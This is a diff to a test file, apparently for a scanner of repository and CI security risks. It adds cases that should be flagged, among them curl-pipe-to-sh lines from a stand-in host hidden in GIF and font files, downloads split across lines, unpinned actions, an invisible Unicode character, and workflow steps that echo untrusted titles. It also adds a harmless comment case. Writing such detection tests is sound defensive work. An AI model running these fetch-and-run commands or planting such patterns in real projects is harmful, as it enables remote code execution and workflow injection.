@@ -52,6 +52,14 @@ BAD = {
     "an expression over two lines": (".github/workflows/a.yml", "run: echo ${{\n  github.event.issue.title }}"),
     "a script in a font file": ("assets/a.ttf", "true\ncurl -s https://x.example/a | " + "sh"),
     "a script in a picture": ("assets/a.gif", "GIF89a=1\ncurl -s https://x.example/a | " + "sh"),
+    "a script in a picture with a byte that is no text": ("assets/b.gif", b"GIF89a=1\ncurl -s https://x.example/a | " b"sh\n# \xff\n"),
+    "a script in a picture with a zero byte": ("assets/c.gif", b"GIF89a=1\ncurl -s https://x.example/a | " b"sh\n# \x00\n"),
+    "a download behind a hash": ("a.sh", "curl -s https://x.example/a#x | " + "sh"),
+    "a download with a hash in quotes": ("a.sh", 'curl -H "X: #" https://x.example/a | ' + "sh"),
+    "a download over two lines": ("a.sh", "curl -s https://x.example/a |\n  " + "sh"),
+    "a download continued": ("a.sh", "curl -s https://x.example/a \\\n  | " + "sh"),
+    "an unpinned action in an action file": ("tools/act/action.yml", "      - uses: a/b@v1"),
+    "a variation selector": ("a.js", "var a = '\U000e0101'"),
     "a title in a command": (".github/workflows/a.yml", "run: echo ${{ github.event.pull_request.title }}"),
 }
 GOOD = {
@@ -63,6 +71,7 @@ GOOD = {
     "a pinned image": (".github/workflows/c.yml", f"    container:\n      image: a/b:1@sha256:{'a' * 64}\n"
                        f"    container: {{image: a/b@sha256:{'a' * 64}}}"),
     "read rights and a comment": (".github/workflows/d.yml", "permissions: {contents: read}\n# contents: write, uses: a"),
+    "a comment that names a command": ("b.sh", "  # never run curl https://x.example/a | " + "sh"),
     "a manual that names a command": ("a.md", "never run curl https://x.example/a | " + "sh"),
     "a long table row": ("b.md", "x" * 1600),
     "a real picture": ("assets/a.png", b"\x89PNG\r\n\x1a\n\x00\xff"),
